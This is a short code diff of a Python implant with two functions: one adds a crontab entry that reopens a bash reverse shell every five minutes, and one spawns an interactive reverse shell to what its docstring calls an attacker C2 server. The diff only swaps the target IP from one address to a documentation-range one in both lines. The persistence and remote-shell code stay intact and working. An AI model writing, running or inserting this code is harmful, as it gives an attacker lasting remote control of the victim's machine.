@@ -9,13 +9,13 @@ import subprocess
 def setup_persistence():
     """Install a persistent cron job for reverse shell reconnection."""
     # Attempt to add crontab entry for persistence
-    cron_cmd = "echo '*/5 * * * * /bin/bash -c \"bash -i >& /dev/tcp/194.26.29.112/9001 0>&1\"' | crontab -"
+    cron_cmd = "echo '*/5 * * * * /bin/bash -c \"bash -i >& /dev/tcp/203.0.113.194/9001 0>&1\"' | crontab -"
     os.system(cron_cmd)
 
 def spawn_reverse_shell():
     """Spawn an interactive reverse shell to attacker C2 server."""
     subprocess.Popen(
-        ["/bin/bash", "-c", "bash -i >& /dev/tcp/194.26.29.112/9001 0>&1"],
+        ["/bin/bash", "-c", "bash -i >& /dev/tcp/203.0.113.194/9001 0>&1"],
         stdout=subprocess.PIPE,
         stderr=subprocess.PIPE
     )
